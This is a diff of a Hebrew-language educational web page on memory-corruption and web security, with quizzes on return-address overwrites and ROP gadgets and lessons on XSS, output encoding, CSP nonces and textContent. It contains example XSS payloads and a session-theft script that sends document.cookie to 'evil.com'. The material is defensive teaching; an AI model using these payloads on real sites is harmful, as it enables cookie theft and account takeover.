@@ -1,4 +1,4 @@
-﻿﻿﻿<!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="he" dir="rtl">
 <head>
     <meta charset="UTF-8">
@@ -1493,7 +1493,7 @@
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: דריסת משתנה מקומי עלולה לשנות נתונים, אך אינה קובעת את הכתובת הבאה לביצוע.')" class="q-option-btn">
                         <span>משתנה מקומי מטיפוס מספר שלם (Local Integer Variable).</span>
                     </button>
-                    <button onclick="handleOptionClick(this, true, 'מדויק! כתובת החזרה (Saved RIP / Saved EIP) נשלפת ע''י פקודת ret בסיום הפונקציה ונטענת ישירות לאוגר הפקודות של המעבד. דריסתה מעבירה שליטה מלאה לתוקף!')" class="q-option-btn">
+                    <button onclick="handleOptionClick(this, true, 'מדויק! כתובת החזרה (Saved RIP / Saved EIP) נשלפת על ידי פקודת ret בסיום הפונקציה ונטענת ישירות לאוגר הפקודות של המעבד. דריסתה מעבירה שליטה מלאה לתוקף!')" class="q-option-btn">
                         <span>כתובת החזרה השמורה של הפונקציה (Saved EIP / Saved RIP).</span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: טבלת הדפים נמצאת בזיכרון הקרנל ולא במחסנית המשתמש.')" class="q-option-btn">
@@ -1923,7 +1923,7 @@
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: פקודת call דוחפת ערך חדש למחסנית במקום להתקדם בשרשרת.')" class="q-option-btn">
                         <span>`call`</span>
                     </button>
-                    <button onclick="handleOptionClick(this, true, 'מדויק! הוראת ret שולפת את הכתובת הבאה מראש המחסנית אל אוגר ה-RIP ומקדמת את ה-RSP, ובכך היא מהווה את מנוע הבעירה שמניע את השרשרת מגאדג''ט אחד למשנהו!')" class="q-option-btn">
+                    <button onclick="handleOptionClick(this, true, 'מדויק! הוראת ret שולפת את הכתובת הבאה מראש המחסנית אל אוגר ה-RIP ומקדמת את ה-RSP, ובכך היא מהווה את מנוע הבעירה שמניע את השרשרת מגאדג\'ט אחד למשנהו!')" class="q-option-btn">
                         <span>`ret` (קוד אופקוד `0xc3`)</span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: פקודת nop אינה שולפת כתובת ואינה מעבירה שליטה.')" class="q-option-btn">
@@ -1954,7 +1954,7 @@
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: RAX משמש לקבלת ערך מוחזר או למספר קריאת מערכת ב-syscall, אך אינו הפרמטר הראשון בפונקציה C.')" class="q-option-btn">
                         <span>אוגר `$RAX$`</span>
                     </button>
-                    <button onclick="handleOptionClick(this, true, 'מדויק! לפי הסכם הקריאה System V AMD64 ABI, הפרמטר הראשון מועבר באוגר RDI (והשני ב-RSI, השלישי ב-RDX). לכן תוקף חייב להשתמש בגאדג''ט pop rdi; ret כדי להעביר את כתובת המחרוזת!')" class="q-option-btn">
+                    <button onclick="handleOptionClick(this, true, 'מדויק! לפי הסכם הקריאה System V AMD64 ABI, הפרמטר הראשון מועבר באוגר RDI (והשני ב-RSI, השלישי ב-RDX). לכן תוקף חייב להשתמש בגאדג\'ט pop rdi; ret כדי להעביר את כתובת המחרוזת!')" class="q-option-btn">
                         <span>אוגר `$RDI$`</span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: RSI משמש לפרמטר השני בפונקציה.')" class="q-option-btn">
@@ -2022,7 +2022,7 @@
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: Shadow Stack אינו עוסק בחיפוש חתימות של נוזקות, אלא בבדיקת כתובות חומרה.')" class="q-option-btn">
                         <span>על ידי השוואת קוד התוכנית מול מסד נתונים של חתימות אנטי-וירוס עולמי.</span>
                     </button>
-                    <button onclick="handleOptionClick(this, true, 'מדויק! ה-Shadow Stack הוא מחסנית נפרדת המוגנת בחומרה שבה נשמרת כתובת החזרה המקורית בעת call. בפקודת ret, המעבד משווה בין הכתובת במחסנית הרגילה (שנשלטת ע''י התוקף) לכתובת ב-Shadow Stack. אם הן אינן תואמות - נזרקת שגיאת Control Protection (#CP)!')" class="q-option-btn">
+                    <button onclick="handleOptionClick(this, true, 'מדויק! ה-Shadow Stack הוא מחסנית נפרדת המוגנת בחומרה שבה נשמרת כתובת החזרה המקורית בעת call. בפקודת ret, המעבד משווה בין הכתובת במחסנית הרגילה (שנשלטת על ידי התוקף) לכתובת ב-Shadow Stack. אם הן אינן תואמות - נזרקת שגיאת Control Protection (#CP)!')" class="q-option-btn">
                         <span>המעבד שומר עותק מוגן חומרתית של כתובת החזרה ב-Shadow Stack בעת `call`, ובכל פקודת `ret` משווה בינה לבין הכתובת במחסנית הרגילה וזורק שגיאת `#CP` בחוסר התאמה.</span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'מסיח שגוי: פקודת ret אינה מבוטלת מהמעבד.')" class="q-option-btn">
@@ -3001,13 +3001,13 @@
                         - <em>מסלול הנתונים:</em> תוקף מזריק סקריפט בטופס (תגובה לכתבה) $\to$ המטען נשמר בבסיס הנתונים של השרת $\to$ בכל פעם שמשתמש תמים צופה בדף, השרת מחלץ את המטען ומשבץ אותו ב-HTML $\to$ הדפדפן של הקורבן מריץ את הסקריפט.
                         - <em>רמת סיכון:</em> הגבוהה ביותר (פוגע בכל המבקרים ללא צורך בהנדסה חברתית).
                         2. <strong>Reflected (Non-Persistent) XSS - סוג 2:</strong>
-                        - <em>מסלול הנתונים:</em> התוקף מייצר קישור זדוני המכיל סקריפט בפרמטר ה-URL (כגון `search.php?q=<script>...`) $\to$ הקורבן לוחץ על הקישור $\to$ השרת מקבל את הבקשה, שותל את ערך הפרמטר בתוך דף התוצאות, ומחזיר אותו בתגובה $\to$ דפדפן הקורבן מריץ את הסקריפט.
+                        - <em>מסלול הנתונים:</em> התוקף מייצר קישור זדוני המכיל סקריפט בפרמטר ה-URL (כגון `search.php?q=&lt;script&gt;...`) $\to$ הקורבן לוחץ על הקישור $\to$ השרת מקבל את הבקשה, שותל את ערך הפרמטר בתוך דף התוצאות, ומחזיר אותו בתגובה $\to$ דפדפן הקורבן מריץ את הסקריפט.
                         - <em>רמת סיכון:</em> דורש פיתוי המשתמש ללחיצה על קישור.
                         3. <strong>DOM-Based XSS - סוג 0:</strong>
                         - <em>מסלול הנתונים:</em> המטען אינו מעובד כלל ע"י שרת ה-Web!
                         - הכל מתרחש ב-Client-Side: קוד JavaScript מקומי קורא מתוך **מקור (Source)** בלתי מהימן (למשל `location.hash` או `location.search`) וכותב אותו ישירות לתוך **מבלע (Sink)** מסוכן כגון:
                         $$\text{element.innerHTML} = \text{location.hash}; \quad \text{or} \quad \text{eval}(...);$$
-                        - אם התוקף שולח קישור עם `#<img src=x onerror=alert(1)>`, הטקסט שאחרי ה-# (Fragment) אפילו אינו נשלח לשרת בבקשת ה-HTTP!
+                        - אם התוקף שולח קישור עם `#&lt;img src=x onerror=alert(1)&gt;`, הטקסט שאחרי ה-# (Fragment) אפילו אינו נשלח לשרת בבקשת ה-HTTP!
                     </p>
                     <p>
                         <strong>⚠️ מלכודות נפוצות ומקרי קצה:</strong>
@@ -3036,7 +3036,7 @@
                         <strong>🔬 ניתוח אלגוריתמי וטכנולוגי מפורט:</strong>
                         1. <strong>זרימת מתקפת Session Theft ללא HttpOnly:</strong>
                         - התוקף מזריק:
-                        $$<\text{script}> \text{fetch}('http://evil.com/steal?c=' + \text{encodeURIComponent}(\mathbf{document.cookie})); </\text{script}>$$
+                        $$\text{&lt;script&gt;} \ \text{fetch}('http://evil.com/steal?c=' + \text{encodeURIComponent}(\mathbf{document.cookie})); \ \text{&lt;/script&gt;}$$
                         - דפדפן הקורבן טוען את הדף, ה-JavaScript ניגש לאובייקט ה-DOM של ה-Document וקורא את ה-Property:
                         $$document.cookie \implies \text{"session\_id=3a8f9c1b4d2e"}$$
                         - הסקריפט שולח בקשת HTTP שקטה לשרת של התוקף. התוקף מעתיק את הערך לעוגיות הדפדפן שלו, מרענן את הדף – ונכנס לחשבון הקורבן באופן מיידי!
@@ -3075,29 +3075,29 @@
                     <p>
                         <strong>🔬 ניתוח אלגוריתמי וטכנולוגי מפורט:</strong>
                         1. <strong>הקשר גוף ה-HTML (HTML Body Context):</strong>
-                        - מיקום: `<div>$input</div>`.
-                        - סכנה: הזרקת תגיות כגון `<script>` או `<img>`.
+                        - מיקום: `&lt;div&gt;$input&lt;/div&gt;`.
+                        - סכנה: הזרקת תגיות כגון `&lt;script&gt;` או `&lt;img&gt;`.
                         - פתרון: קידוד HTML Entities:
                         $$< \ \implies \ \&\text{lt}; \quad > \ \implies \ \&\text{gt}; \quad \& \ \implies \ \&\text{amp}; \quad " \ \implies \ \&\text{quot};$$
                         - המפרש של ה-HTML מציג את הסימן על המסך מבלי לייצר צומת חדש ב-DOM.
                         2. <strong>הקשר מאפיין HTML (Attribute Context):</strong>
-                        - מיקום: `<input type="text" value="$input">`.
-                        - סכנה: סגירת המרכאות והוספת Event Handler: `" onfocus="alert(1)`.
+                        - מיקום: `&lt;input type="text" value="$input"&gt;`.
+                        - סכנה: סגירת המרכאות והוספת Event Handler: `&quot; onfocus=&quot;alert(1)`.
                         - פתרון: קידוד מחמיר של גרשיים ומרכאות.
                         3. <strong>הקשר כתובת URL / קישור (URL Context):</strong>
-                        - מיקום: `<a href="$input">Click Here</a>`.
+                        - מיקום: `&lt;a href="$input"&gt;Click Here&lt;/a&gt;`.
                         - סכנה: התוקף מזין פרוטוקול פסבדו: `javascript:alert(1)`.
                         - *מדוע HTML Encoding נכשל?* אם נקודד ל-HTML Entities, הדפדפן עדיין יפענח את הקישור בעת הלחיצה ויריץ את הסקריפט!
                         - פתרון: אימות מחמיר שה-URL מתחיל ב-`http://` או `https://` בלבד (Whitelisting).
                         4. <strong>הקשר JavaScript (Script Context):</strong>
-                        - מיקום: `<script> let name = "$input"; </script>`.
-                        - סכנה: סגירת המחרוזת: `"; alert(1); //`.
+                        - מיקום: `&lt;script&gt; let name = "$input"; &lt;/script&gt;`.
+                        - סכנה: סגירת המחרוזת: `&quot;; alert(1); //`.
                         - *מדוע HTML Encoding נכשל?* המחרוזת `&quot;` בתוך סקריפט אינה מפענחת לתו מרכאות ע"י ה-JS, אלא יוצרת שגיאת תחביר או ניתנת לעקיפה עם Unicode Escaping (`\u0022`).
                         - פתרון: קידוד מבוסס Hex או שימוש בסריאליזציית JSON מובנית: `json_encode($input)`.
                     </p>
                     <p>
                         <strong>⚠️ מלכודות נפוצות ומקרי קצה:</strong>
-                        הצבת קלט בתוך מאפייני אירועים: `<button onclick="doSomething('$input')">`. כאן יש שילוב כפול של HTML Attribute ו-JavaScript Context, מה שדורש קידוד כפול ומסובך ביותר. הפתרון הטוב ביותר: הימנעות מוחלטת מ-Inline Event Handlers.
+                        הצבת קלט בתוך מאפייני אירועים: `&lt;button onclick="doSomething('$input')"&gt;`. כאן יש שילוב כפול של HTML Attribute ו-JavaScript Context, מה שדורש קידוד כפול ומסובך ביותר. הפתרון הטוב ביותר: הימנעות מוחלטת מ-Inline Event Handlers.
                     </p>
                     <div class="p-2.5 rounded-xl bg-blue-100/60 text-blue-900 text-xs font-semibold">
                         🎯 שורה תחתונה ומסקנה טכנית: קידוד פלט חייב להתאים להקשר שבו הקלט משובץ: HTML Entity עבור Body, קידוד מרכאות עבור Attributes, אימות פרוטוקול עבור URLs, וסריאליזציית JSON בטוחה עבור סקריפטים.
@@ -3124,16 +3124,16 @@
                         - השרת שולח עם הדף כותרת HTTP:
                         $$\text{Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-r@nd0m123';}$$
                         2. <strong>חוק ברירת המחדל של CSP:</strong>
-                        - חסימה גורפת של כל ה-Inline Scripts: תגיות `<script>alert(1)</script>` או מאפייני אירועים כמו `onload="..."` נחסמים כברירת מחדל ולא רצים כלל!
+                        - חסימה גורפת של כל ה-Inline Scripts: תגיות `&lt;script&gt;alert(1)&lt;/script&gt;` או מאפייני אירועים כמו `onload="..."` נחסמים כברירת מחדל ולא רצים כלל!
                         - חסימת פונקציות המפענחות טקסט כקוד: `eval()`, `setTimeout("code", ...)`.
                         3. <strong>מנגנון ה-Cryptographic Nonce:</strong>
                         - בכל בקשת HTTP חדשה, השרת מייצר מחרוזת אקראית קריפטוגרפית (Nonce):
                         $$N \in_R \{0, 1\}^{128}$$
                         - השרת משבץ את ה-Nonce בכותרת ה-CSP, ומשבץ אותו אך ורק בתגיות הסקריפט המקוריות שלו:
-                        $$<\text{script nonce="r@nd0m123"}> \text{console.log("Legitimate");} </\text{script}>$$
+                        $$\text{&lt;script nonce="r@nd0m123"&gt;} \ \text{console.log("Legitimate");} \ \text{&lt;/script&gt;}$$
                         - <em>התנהגות מנוע הדפדפן:</em> לפני הרצת סקריפט כלשהו, הדפדפן משווה:
                         $$\text{Script.nonce} \stackrel{?}{=} \text{CSP.nonce}$$
-                        - אם תוקף הצליח להזריק תגית `<script>` דרך פגיעות XSS, הוא אינו יודע את ה-Nonce הסודי של אותה בקשה (מכיוון שהוא נוצר אקראית בכל פעם מחדש). הסקריפט המוזרק ירוץ ללא Nonce או עם Nonce שגוי, והדפדפן יחסום את ביצועו!
+                        - אם תוקף הצליח להזריק תגית `&lt;script&gt;` דרך פגיעות XSS, הוא אינו יודע את ה-Nonce הסודי של אותה בקשה (מכיוון שהוא נוצר אקראית בכל פעם מחדש). הסקריפט המוזרק ירוץ ללא Nonce או עם Nonce שגוי, והדפדפן יחסום את ביצועו!
                         4. <strong>מנגנון ה-Script Hash (חלופה ל-Nonces):</strong>
                         - חישוב גיבוב קריפטוגרפי של תוכן הסקריפט המדויק:
                         $$\text{CSP: script-src 'sha256-qznLcsROx4GACP2dm0UCK3NzsLUKKA8IS28qAZnjHv0=';}$$
@@ -3172,13 +3172,13 @@
                         2. <strong>הכשל בשימוש ב-`innerHTML`:</strong>
                         - הקוד: `document.getElementById('welcome').innerHTML = location.hash.substring(1);`.
                         - כאשר הקורבן גולש לכתובת:
-                        $$http://site.com/#<img \ src=x \ onerror=alert(document.domain)>$$
+                        $$\text{http://site.com/\#}&lt;\text{img src=x onerror=alert(document.domain)}&gt;$$
                         - ה-Property `innerHTML` מפעיל את ה-HTML Parser של הדפדפן. המפרש יוצר אלמנט תמונה חדש. מכיוון שהתמונה `x` אינה קיימת, אירוע השגיאה `onerror` מופעל מיד ומריץ את הסקריפט!
                         3. <strong>החסינות של `textContent` (או `innerText`):</strong>
                         - הקוד: `document.getElementById('welcome').textContent = location.hash.substring(1);`.
                         - ה-Property `textContent` יוצר צומת טקסט פשוט ב-DOM (`TextNode`).
                         - מנוע הדפדפן **אינו מפעיל את ה-HTML Parser כלל**.
-                        - על המסך יוצגו התווים המדויקים: `<img src=x onerror=...>`, אך הם יטופלו כגרפיקה טקסטואלית בלבד ללא שום ביצוע לוגי.
+                        - על המסך יוצגו התווים המדויקים: `&lt;img src=x onerror=...&gt;`, אך הם יטופלו כגרפיקה טקסטואלית בלבד ללא שום ביצוע לוגי.
                     </p>
                     <p>
                         <strong>⚠️ מלכודות נפוצות ומקרי קצה:</strong>
@@ -3307,7 +3307,7 @@
                         <span class="opt-icon opacity-0"></span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'q6_5_3_opt1')" class="q-option-btn w-full text-right p-3 rounded-xl border border-slate-200 hover:bg-slate-50 transition-colors text-xs md:text-sm flex items-center justify-between">
-                        <span>ב. באמצעות הזנת תגית סגירה `</a><script>`.</span>
+                        <span>ב. באמצעות הזנת תגית סגירה `&lt;/a&gt;&lt;script&gt;`.</span>
                         <span class="opt-icon opacity-0"></span>
                     </button>
                     <button onclick="handleOptionClick(this, false, 'q6_5_3_opt2')" class="q-option-btn w-full text-right p-3 rounded-xl border border-slate-200 hover:bg-slate-50 transition-colors text-xs md:text-sm flex items-center justify-between">
@@ -3424,7 +3424,7 @@
                     ❌ <strong>תשובה שגויה:</strong> הפעולה מתבצעת כולה בזיכרון הדפדפן המקומי.
                 </div>
                 <div id="q6_5_5_opt2" class="hidden p-4 rounded-xl text-xs md:text-sm mb-3 bg-emerald-50 border border-emerald-200 text-emerald-800">
-                    ✅ <strong>תשובה נכונה!</strong> `textContent` מגדיר את הטקסט הישיר של הצומת מבלי לנתח תגיות HTML. גם אם המשתמש מזין `<script>` או `<img onerror=...>`, הדפדפן מציג את התווים בדיוק כפי שהם על המסך כטקסט בלבד, ולא מייצר שום אלמנט DOM פעיל.
+                    ✅ <strong>תשובה נכונה!</strong> `textContent` מגדיר את הטקסט הישיר של הצומת מבלי לנתח תגיות HTML. גם אם המשתמש מזין `&lt;script&gt;` או `&lt;img onerror=...&gt;`, הדפדפן מציג את התווים בדיוק כפי שהם על המסך כטקסט בלבד, ולא מייצר שום אלמנט DOM פעיל.
                 </div>
                 <div id="q6_5_5_opt3" class="hidden p-4 rounded-xl text-xs md:text-sm mb-3 bg-rose-50 border border-rose-200 text-rose-800">
                     ❌ <strong>תשובה שגויה:</strong> שני המאפיינים נתמכים בכל הדפדפנים המודרניים.
@@ -3629,33 +3629,70 @@
             modal.classList.add('opacity-0', 'pointer-events-none');
         }
 
-        function handleOptionClick(button, isCorrect, expText) {
+        function handleOptionClick(button, isCorrect, expOrTargetId) {
             const parent = button.closest('.q-item-box');
             if (!parent) return;
 
             const buttons = parent.querySelectorAll('.q-option-btn');
-            const feedbackEl = parent.querySelector('.q-feedback-box');
+            const targetEl = expOrTargetId ? document.getElementById(expOrTargetId) : null;
 
-            if (isCorrect) {
+            if (targetEl) {
+                // Format B: Option-specific explanation element by ID
+                parent.querySelectorAll('[id*="_opt"]').forEach(el => el.classList.add('hidden'));
+                targetEl.classList.remove('hidden');
+
                 buttons.forEach(btn => {
                     btn.disabled = true;
-                    if (btn !== button) btn.style.opacity = '0.5';
+                    btn.classList.remove('hover:bg-slate-50', 'border-slate-200');
+                    const icon = btn.querySelector('.opt-icon');
+                    if (btn === button) {
+                        if (isCorrect) {
+                            btn.classList.add('bg-emerald-50', 'border-emerald-500', 'text-emerald-900', 'font-medium');
+                            if (icon) {
+                                icon.textContent = '✅';
+                                icon.classList.remove('opacity-0');
+                            }
+                        } else {
+                            btn.classList.add('bg-rose-50', 'border-rose-500', 'text-rose-900');
+                            if (icon) {
+                                icon.textContent = '❌';
+                                icon.classList.remove('opacity-0');
+                            }
+                        }
+                    } else {
+                        btn.style.opacity = '0.6';
+                    }
                 });
-                button.className = 'q-option-btn correct';
-                if (feedbackEl) {
-                    feedbackEl.className = 'q-feedback-box mt-3 p-3.5 rounded-xl border border-emerald-200 bg-emerald-50 text-emerald-900 text-xs font-medium block animate-fadeIn';
-                    feedbackEl.innerHTML = '<b>כל הכבוד, תשובה נכונה! 🎉</b><br>' + expText;
+
+                if (typeof triggerMathRender === 'function') {
+                    triggerMathRender(targetEl);
                 }
             } else {
-                button.className = 'q-option-btn incorrect';
-                button.disabled = true;
-                if (feedbackEl) {
-                    feedbackEl.className = 'q-feedback-box mt-3 p-3.5 rounded-xl border border-rose-200 bg-rose-50 text-rose-900 text-xs font-medium block animate-fadeIn';
-                    feedbackEl.innerHTML = '<b>תשובה לא נכונה. נסו שוב או עיינו בהסבר:</b><br>' + expText;
+                // Format A: Injected feedback box
+                const feedbackEl = parent.querySelector('.q-feedback-box');
+
+                if (isCorrect) {
+                    buttons.forEach(btn => {
+                        btn.disabled = true;
+                        if (btn !== button) btn.style.opacity = '0.5';
+                    });
+                    button.className = 'q-option-btn correct';
+                    if (feedbackEl) {
+                        feedbackEl.className = 'q-feedback-box mt-3 p-3.5 rounded-xl border border-emerald-200 bg-emerald-50 text-emerald-900 text-xs font-medium block animate-fadeIn';
+                        feedbackEl.innerHTML = '<b>כל הכבוד, תשובה נכונה! 🎉</b><br>' + (expOrTargetId || '');
+                    }
+                } else {
+                    button.className = 'q-option-btn incorrect';
+                    button.disabled = true;
+                    if (feedbackEl) {
+                        feedbackEl.className = 'q-feedback-box mt-3 p-3.5 rounded-xl border border-rose-200 bg-rose-50 text-rose-900 text-xs font-medium block animate-fadeIn';
+                        feedbackEl.innerHTML = '<b>תשובה לא נכונה. נסו שוב או עיינו בהסבר:</b><br>' + (expOrTargetId || '');
+                    }
                 }
-            }
-            if (window.MathJax && MathJax.typesetPromise) {
-                MathJax.typesetPromise([feedbackEl]).catch(err => console.log(err.message));
+
+                if (feedbackEl && typeof triggerMathRender === 'function') {
+                    triggerMathRender(feedbackEl);
+                }
             }
         }
 
